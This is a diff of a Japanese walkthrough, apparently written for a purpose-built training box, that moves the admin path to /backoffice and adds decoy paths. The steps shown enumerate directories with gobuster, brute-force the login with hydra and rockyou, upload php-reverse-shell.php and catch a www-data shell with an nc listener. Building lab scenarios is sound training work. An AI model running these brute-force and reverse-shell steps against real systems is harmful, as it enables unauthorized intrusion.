@@ -18,35 +18,37 @@ curl -fsSL -o ~/wl/rockyou-75.txt \
 ```bash
 gobuster dir -u http://box1-web.local/ -w ~/wl/common.txt
 ```
-→ トップは普通の企業サイトだが、`/admin_login`（ログイン）と `/admin`（要認証）が隠れている。
+→ トップは普通の企業サイトだが、裏に複数のパスが隠れている。`/blog` `/news` `/careers` は
+中身のないダミー（デコイ）で行き止まり。**管理画面の入口は `/backoffice`**。
+`/admin` を手で叩いても出ないので、列挙結果を 1 つずつ見て当たりを選ぶ。
 
 ## 2. ブルートフォース（hydra）
 ```bash
 hydra -l admin -P ~/wl/rockyou-75.txt box1-web.local \
-  http-post-form "/admin_login/:username=^USER^&password=^PASS^:Invalid credentials"
+  http-post-form "/backoffice/:username=^USER^&password=^PASS^:Invalid credentials"
 ```
 → `admin:felicidad`（約2000番目。当たるまで少し時間がかかる＝攻撃してる感）。
 
 ## 3. ログイン → アップロード機能
-ブラウザ `http://localhost:8080/admin_login/` でログイン → `/admin/` に資料アップロードフォーム。
+ブラウザ `http://localhost:8080/backoffice/` でログイン → 同じ `/backoffice/` が資料アップロード画面になる。
 （**保存先ディレクトリは画面に表示されない**ことに注意。）
 
 ## 4. 保存先を特定（gobuster 再実行・ここが肝）
-アップロードしても保存先 URL は教えてくれない。`/admin/` 配下をもう一度列挙して突き止める。
+アップロードしても保存先 URL は教えてくれない。`/backoffice/` 配下をもう一度列挙して突き止める。
 ```bash
-gobuster dir -u http://box1-web.local/admin/ -w ~/wl/common.txt
+gobuster dir -u http://box1-web.local/backoffice/ -w ~/wl/common.txt
 ```
-→ `/admin/uploads/`（`Options +Indexes` で一覧露出・未認証で閲覧可）を発見。
+→ `/backoffice/uploads/`（`Options +Indexes` で一覧露出・未認証で閲覧可）を発見。
 
 ## 5. リバースシェルの設置
 ```bash
 # 攻撃箱で待ち受け（tmux の別ペイン推奨）
 nc -lvnp 4444
 ```
-`/admin/` のフォームから `~/exploits/box1/php-reverse-shell.php` をアップロード。
+`/backoffice/` のフォームから `~/exploits/box1/php-reverse-shell.php` をアップロード。
 
 ## 6. 発火 → www-data シェル
-ブラウザで `http://localhost:8080/admin/uploads/php-reverse-shell.php` にアクセス → 攻撃箱に www-data シェル。
+ブラウザで `http://localhost:8080/backoffice/uploads/php-reverse-shell.php` にアクセス → 攻撃箱に www-data シェル。
 
 ## 7. シェルの安定化（dumb shell → PTY）
 box1 には `python3` が入っているのでお約束が使える。
